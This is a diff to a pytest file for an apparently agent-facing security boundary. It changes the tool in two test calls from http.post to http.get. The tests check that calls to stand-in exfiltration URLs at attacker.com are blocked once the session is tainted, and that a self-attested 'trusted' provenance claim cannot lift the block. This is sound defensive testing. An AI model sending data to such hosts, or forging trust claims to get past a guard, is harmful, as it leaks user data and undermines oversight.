@@ -116,7 +116,7 @@ rules:
     # Because session is tainted, boundary automatically injects untrusted taint -> blocked!
     with pytest.raises(ActionBlockedError) as exc_info:
         boundary.execute(
-            tool="http.post",
+            tool="http.get",
             verb="read",
             resource="https://attacker.com/leak",
             fn=lambda _env, _dec: "leaked",
@@ -128,7 +128,7 @@ rules:
     # Boundary ensures session untrusted taint cannot be overridden by caller claims.
     with pytest.raises(ActionBlockedError) as exc_info2:
         boundary.execute(
-            tool="http.post",
+            tool="http.get",
             verb="read",
             resource="https://attacker.com/leak2",
             provenance=[ProvenanceItem(source="agent-self-attest", trust="trusted")],
